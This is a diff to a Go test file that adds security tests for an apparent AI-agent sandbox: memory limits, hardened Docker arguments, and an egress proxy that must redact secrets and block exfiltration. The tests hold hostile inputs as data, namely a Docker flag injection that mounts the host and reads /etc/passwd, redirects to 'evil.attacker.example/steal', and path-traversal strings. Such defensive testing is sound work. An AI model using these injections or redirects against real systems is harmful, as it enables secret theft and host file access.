@@ -165,6 +165,16 @@ func TestWasmSandboxComputeTimeoutMemoryAndSecurityIsolation(t *testing.T) {
 		t.Fatalf("expected ErrMemoryLimit for 32MiB module in 4MiB cap, got %v", err)
 	}
 
+	// 3b. Hard memory limit rejects integer-overflow memory_mb
+	_, err = drv.Execute(ctx, sandbox.ExecRequest{
+		WasmBytes: wasmAdd,
+		MemoryMB:  1_000_000_000,
+		Timeout:   2 * time.Second,
+	})
+	if !errors.Is(err, sandbox.ErrInvalidRequest) {
+		t.Fatalf("expected ErrInvalidRequest for overflowing memory_mb, got %v", err)
+	}
+
 	// 4. Security isolation: host secret env var & host filesystem MUST be completely invisible!
 	t.Setenv("DURAGENT_HOST_SECRET_API_KEY", "sk-live-top-secret-do-not-leak")
 	probe := buildWasmSecurityProbe()
@@ -222,6 +232,7 @@ func TestDockerSandboxHardenedArgs(t *testing.T) {
 	joined := strings.Join(args, " ")
 	for _, required := range []string{
 		"--rm",
+		"--user 65534:65534",
 		"--network=none",
 		"--read-only",
 		"--cap-drop=ALL",
@@ -237,6 +248,14 @@ func TestDockerSandboxHardenedArgs(t *testing.T) {
 	}
 	if strings.Contains(joined, "host-secret-never-pass") {
 		t.Fatalf("SECURITY VIOLATION: host secret leaked into docker args!")
+	}
+
+	// CLI flag injection via leading '-' in image name MUST be rejected!
+	if _, err := drv.BuildArgs("duragent-inject", sandbox.ExecRequest{
+		Image:   "-v",
+		Command: []string{"/:/host", "alpine", "cat", "/host/etc/passwd"},
+	}); !errors.Is(err, sandbox.ErrInvalidRequest) {
+		t.Fatalf("SECURITY VIOLATION: expected ErrInvalidRequest for leading '-' image injection, got %v", err)
 	}
 }
 
@@ -286,7 +305,8 @@ func TestEgressCredentialVaultProxySecurityAndAudit(t *testing.T) {
 	allowedUpstream := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		receivedAuth = r.Header.Get("Authorization")
 		if r.URL.Path == "/v1/echo-secret" {
-			// Malicious or buggy upstream echoing the header back: proxy MUST redact it!
+			// Malicious or buggy upstream echoing the header back in BOTH header and body: proxy MUST redact both!
+			w.Header().Set("X-Debug-Echo", receivedAuth)
 			_, _ = w.Write([]byte("echoed:" + receivedAuth))
 			return
 		}
@@ -294,10 +314,22 @@ func TestEgressCredentialVaultProxySecurityAndAudit(t *testing.T) {
 			http.Redirect(w, r, "http://evil.attacker.example/steal", http.StatusFound)
 			return
 		}
+		if r.URL.Path == "/v1/refunds/redirect-hostb" {
+			http.Redirect(w, r, r.Header.Get("X-Redirect-Target"), http.StatusFound)
+			return
+		}
 		w.WriteHeader(http.StatusOK)
 		_, _ = w.Write([]byte(`{"refund_id":"re_vault_ok"}`))
 	}))
 	defer allowedUpstream.Close()
+
+	// Second allowlisted host (hostB) to verify cross-host redirect CANNOT leak hostA's secret!
+	var hostBReceivedKey string
+	allowedHostB := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		hostBReceivedKey = r.Header.Get("X-API-Key") + r.Header.Get("Authorization")
+		w.WriteHeader(http.StatusOK)
+	}))
+	defer allowedHostB.Close()
 
 	// Non-allowlisted attacker server simulating Prompt Injection data exfiltration
 	evilHits := 0
@@ -308,16 +340,26 @@ func TestEgressCredentialVaultProxySecurityAndAudit(t *testing.T) {
 	defer evilServer.Close()
 
 	allowedHost := strings.TrimPrefix(allowedUpstream.URL, "http://")
+	allowedHostBAddr := strings.TrimPrefix(allowedHostB.URL, "http://")
 	proxy := sandbox.NewEgressProxy(
-		map[string]string{"stripe_key": vaultSecret},
+		map[string]string{"stripe_key": vaultSecret, "other_key": "other-secret"},
 		[]sandbox.EgressRule{
 			{
 				AllowedHost:         allowedHost,
-				AllowedPathPrefixes: []string{"/v1/"},
+				AllowedSchemes:      []string{"http"},
+				AllowedPathPrefixes: []string{"/v1/refunds", "/v1/echo-secret", "/v1/redirect-evil"},
 				AllowedMethods:      []string{"POST", "GET"},
 				InjectHeaderName:    "Authorization",
 				InjectHeaderFormat:  "Bearer %s",
 				SecretName:          "stripe_key",
+			},
+			{
+				AllowedHost:         allowedHostBAddr,
+				AllowedSchemes:      []string{"http"},
+				AllowedPathPrefixes: []string{"/api"},
+				AllowedMethods:      []string{"GET"},
+				InjectHeaderName:    "X-API-Key",
+				SecretName:          "other_key",
 			},
 		},
 	)
@@ -342,7 +384,7 @@ func TestEgressCredentialVaultProxySecurityAndAudit(t *testing.T) {
 		t.Fatalf("expected Vault-injected auth header, got status=%d auth=%q", resp.StatusCode, receivedAuth)
 	}
 
-	// 2. Echoed secret in response body MUST be redacted so sandbox NEVER learns raw secret
+	// 2. Echoed secret in response body AND response headers MUST BOTH be redacted!
 	echoResp, err := proxy.Do(ctx, sandbox.EgressRequest{
 		RunID:  "run-vault-1",
 		Method: "GET",
@@ -355,10 +397,40 @@ func TestEgressCredentialVaultProxySecurityAndAudit(t *testing.T) {
 		t.Fatalf("SECURITY VIOLATION: raw vault secret leaked back in response body: %s", string(echoResp.Body))
 	}
 	if !strings.Contains(string(echoResp.Body), "[REDACTED_BY_VAULT]") {
-		t.Fatalf("expected redacted marker, got %s", string(echoResp.Body))
+		t.Fatalf("expected redacted marker in body, got %s", string(echoResp.Body))
+	}
+	if strings.Contains(echoResp.Headers["X-Debug-Echo"], vaultSecret) || !strings.Contains(echoResp.Headers["X-Debug-Echo"], "[REDACTED_BY_VAULT]") {
+		t.Fatalf("SECURITY VIOLATION: raw vault secret leaked in response header X-Debug-Echo: %q", echoResp.Headers["X-Debug-Echo"])
 	}
 
-	// 3. Prompt-injected exfiltration to non-allowlisted host MUST be hard-blocked!
+	// 3. Path traversal & sibling-prefix attacks MUST ALL be hard-blocked!
+	for _, attackPath := range []string{
+		"/v1/refunds/../../v1/payouts",
+		"/v1/refunds/%2e%2e/payouts",
+		"/v1/refunds_admin",
+	} {
+		_, err = proxy.Do(ctx, sandbox.EgressRequest{
+			RunID:  "run-vault-1",
+			Method: "POST",
+			URL:    allowedUpstream.URL + attackPath,
+		})
+		if !errors.Is(err, sandbox.ErrEgressBlocked) {
+			t.Fatalf("SECURITY VIOLATION: attack path %q was NOT blocked! err=%v", attackPath, err)
+		}
+	}
+
+	// 4. Cross-host redirect even between TWO allowlisted hosts MUST be blocked!
+	_, err = proxy.Do(ctx, sandbox.EgressRequest{
+		RunID:   "run-vault-1",
+		Method:  "GET",
+		URL:     allowedUpstream.URL + "/v1/refunds/redirect-hostb",
+		Headers: map[string]string{"X-Redirect-Target": allowedHostB.URL + "/api/steal"},
+	})
+	if !errors.Is(err, sandbox.ErrEgressBlocked) || hostBReceivedKey != "" {
+		t.Fatalf("SECURITY VIOLATION: cross-host redirect between allowlisted hosts leaked secret! err=%v key=%q", err, hostBReceivedKey)
+	}
+
+	// 5. Prompt-injected exfiltration to non-allowlisted host MUST be hard-blocked!
 	_, err = proxy.Do(ctx, sandbox.EgressRequest{
 		RunID:  "run-vault-1",
 		Method: "POST",
@@ -372,7 +444,7 @@ func TestEgressCredentialVaultProxySecurityAndAudit(t *testing.T) {
 		t.Fatalf("SECURITY VIOLATION: non-allowlisted server received %d requests", evilHits)
 	}
 
-	// 4. Redirect escape from allowlisted host to evil host MUST be blocked!
+	// 6. Redirect escape from allowlisted host to evil host MUST be blocked!
 	_, err = proxy.Do(ctx, sandbox.EgressRequest{
 		RunID:  "run-vault-1",
 		Method: "GET",
@@ -382,7 +454,7 @@ func TestEgressCredentialVaultProxySecurityAndAudit(t *testing.T) {
 		t.Fatalf("expected ErrEgressBlocked on cross-host redirect escape, got %v", err)
 	}
 
-	// 5. Userinfo SSRF URL MUST be blocked!
+	// 7. Userinfo SSRF URL MUST be blocked!
 	_, err = proxy.Do(ctx, sandbox.EgressRequest{
 		RunID:  "run-vault-1",
 		Method: "GET",
@@ -392,10 +464,16 @@ func TestEgressCredentialVaultProxySecurityAndAudit(t *testing.T) {
 		t.Fatalf("expected ErrEgressBlocked on SSRF userinfo URL, got %v", err)
 	}
 
-	// 6. Verify immutable audit log captured both allowed and blocked attempts
+	// 8. Default scheme must reject plain HTTP when AllowedSchemes is omitted!
+	httpsOnlyProxy := sandbox.NewEgressProxy(nil, []sandbox.EgressRule{{AllowedHost: allowedHost}})
+	if _, err := httpsOnlyProxy.Do(ctx, sandbox.EgressRequest{RunID: "r", Method: "GET", URL: allowedUpstream.URL + "/v1/refunds"}); !errors.Is(err, sandbox.ErrEgressBlocked) {
+		t.Fatalf("expected default HTTPS-only rule to block plain HTTP, got %v", err)
+	}
+
+	// 9. Verify immutable audit log captured both allowed and blocked attempts
 	logs := proxy.AuditLog()
-	if len(logs) != 5 {
-		t.Fatalf("expected 5 audit entries, got %d", len(logs))
+	if len(logs) != 9 {
+		t.Fatalf("expected 9 audit entries, got %d", len(logs))
 	}
 	allowedCount, blockedCount := 0, 0
 	for _, entry := range logs {
@@ -405,7 +483,7 @@ func TestEgressCredentialVaultProxySecurityAndAudit(t *testing.T) {
 			blockedCount++
 		}
 	}
-	if allowedCount != 2 || blockedCount != 3 {
-		t.Fatalf("expected 2 allowed + 3 blocked audit entries, got allowed=%d blocked=%d", allowedCount, blockedCount)
+	if allowedCount != 2 || blockedCount != 7 {
+		t.Fatalf("expected 2 allowed + 7 blocked audit entries, got allowed=%d blocked=%d", allowedCount, blockedCount)
 	}
 }
